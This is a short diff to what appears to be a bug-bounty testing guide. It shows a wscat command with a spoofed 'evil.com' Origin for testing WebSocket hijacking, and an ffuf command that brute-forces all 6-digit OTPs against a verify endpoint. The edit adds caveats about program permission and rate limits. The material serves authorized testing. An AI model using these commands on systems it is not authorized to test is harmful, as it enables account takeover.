@@ -563,7 +563,8 @@ wscat -c "wss://target.com/ws" -H "Origin: https://target.com.evil.com"
 
 ### Pattern 1: OTP Brute Force (no rate limit)
 ```bash
-# Try all 6-digit OTPs
+# Try all 6-digit OTPs — 10^6 requests: only if the program permits brute force;
+# respect its rate limit and stop at lockout. Use a test account you own.
 ffuf -u "https://target.com/api/verify-otp" \
   -X POST \
   -H "Content-Type: application/json" \
